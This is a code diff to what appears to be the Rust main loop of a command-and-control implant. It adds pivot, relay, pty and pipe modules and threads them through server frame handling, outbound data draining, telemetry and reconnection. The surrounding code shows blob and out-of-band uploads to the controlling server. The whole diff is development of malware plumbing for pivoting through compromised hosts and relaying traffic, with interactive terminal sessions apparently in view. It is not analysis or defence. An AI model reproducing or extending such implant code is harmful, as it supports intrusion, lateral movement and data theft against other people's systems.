@@ -8,7 +8,11 @@ mod dohwire;
 mod hbpolicy;
 mod noise;
 mod pb;
+mod pipe;
+mod pivot;
 mod proxy;
+mod pty;
+mod relay;
 mod runtime;
 mod ratelimit;
 mod serverkey;
@@ -25,6 +29,7 @@ mod embedded {
     include!(concat!(env!("OUT_DIR"), "/embedded_config.rs"));
 }
 
+use std::sync::Arc;
 use std::time::{Duration, Instant};
 
 use prost::Message;
@@ -32,6 +37,8 @@ use prost::Message;
 use crate::blobout::BlobOutbox;
 use crate::client::{Client, ClientError};
 use crate::config::ImplantConfig;
+use crate::pivot::PivotManager;
+use crate::relay::RelayManager;
 use crate::runtime::{AcceptOutcome, TaskRuntime};
 use crate::telemetry::{build_telemetry_frame, TelemetrySnapshot, TELEMETRY_INTERVAL_SECS};
 
@@ -97,11 +104,21 @@ fn handle_frame(
     client: &mut Client,
     rt: &mut TaskRuntime,
     blob: &mut BlobOutbox,
+    pivots: &Arc<PivotManager>,
+    relays: &Arc<RelayManager>,
     frame: pb::Frame,
     pending_results: &mut Vec<pb::TaskResult>,
     pending_controls: &mut Vec<pb::ControlMessage>,
 ) {
     let ftype = frame_type(&frame);
+    if ftype == pb::FrameType::Pivot as i32 {
+        pivots.handle_frame(frame);
+        return;
+    }
+    if ftype == pb::FrameType::Relay as i32 {
+        relays.handle_frame(frame);
+        return;
+    }
     if ftype == pb::FrameType::Control as i32 {
         let Ok(cm) = pb::ControlMessage::decode(frame.payload.as_slice()) else {
             eprintln!("bad control frame");
@@ -195,6 +212,8 @@ fn handle_frame(
 async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
     let (mut rt, mut result_rx, notify) = TaskRuntime::new(cfg.max_concurrent_tasks as usize);
     let mut blob = BlobOutbox::new();
+    let pivots = Arc::new(PivotManager::new());
+    let relays = relay::global().clone();
     let mut pending_results: Vec<pb::TaskResult> = Vec::new();
     let mut pending_controls: Vec<pb::ControlMessage> = Vec::new();
     let stats_start = Instant::now();
@@ -294,14 +313,16 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
             // OOB handoff uploads (if offered by the server) run before the
             // bundle is assembled; Collect then yields pending BLOB_INIT /
             // FRAME_TYPE_BLOB / BLOB_FINALIZE frames and control messages.
+            let mut extra_frames: Vec<pb::Frame> = pivots.drain_outbound(32, 256 << 10);
+            extra_frames.extend(relays.drain_outbound(32, 256 << 10));
             blob.upload_oob(client.oob_http()).await;
             let (blob_controls, blob_frames) = blob.collect();
+            extra_frames.extend(blob_frames);
             let mut controls = pending_controls.clone();
             controls.extend(blob_controls);
             let telemetry_due = next_telemetry_at
                 .map(|t| Instant::now() >= t)
                 .unwrap_or(true);
-            let mut extra_frames: Vec<pb::Frame> = blob_frames;
             if telemetry_due {
                 let (running, queued) = rt.snapshot();
                 let (completed, failed) = rt.task_counts();
@@ -316,10 +337,10 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                     tasks_running: running,
                     tasks_queued: queued,
                     blob_pending: blob.pending(),
-                    pivots_active: 0,
+                    pivots_active: pivots.active(),
                     traffic_blob_kbps: if client.blob_kbps > 0 { Some(client.blob_kbps) } else { None },
                     traffic_tasks_per_min: if client.tasks_per_min > 0 { Some(client.tasks_per_min) } else { None },
-                    interactive_boost: rt.interactive_boosted(),
+                    interactive_boost: rt.interactive_boosted() || pivots.pty_active() > 0,
                 };
                 match build_telemetry_frame(&snap) {
                     Ok(tf) => extra_frames.push(tf),
@@ -354,6 +375,8 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                         continue;
                     }
                     eprintln!("transport lost; re-handshaking");
+                    pivots.close_all();
+                    relays.close_all();
                     rt.abort_all();
                     blob.on_transport_lost();
                     client.reset_transport();
@@ -376,7 +399,16 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
         }
         if let Some(resp) = poll_resp {
             for frame in resp.frames {
-                handle_frame(&mut client, &mut rt, &mut blob, frame, &mut pending_results, &mut pending_controls);
+                handle_frame(
+                    &mut client,
+                    &mut rt,
+                    &mut blob,
+                    &pivots,
+                    &relays,
+                    frame,
+                    &mut pending_results,
+                    &mut pending_controls,
+                );
             }
             client.after_poll_control();
         }
@@ -385,7 +417,13 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                 enqueue_result(&mut blob, &mut pending_results, res);
             }
         }
-        let delay = if !pending_results.is_empty() || !pending_controls.is_empty() || blob.pending() {
+        let delay = if !pending_results.is_empty()
+            || !pending_controls.is_empty()
+            || blob.pending()
+            || pivots.active() > 0
+            || pivots.pending()
+            || relays.busy()
+        {
             Duration::from_millis(50)
         } else if client.probe_due || client.probe_retry_after_report() {
             Duration::from_millis(25)
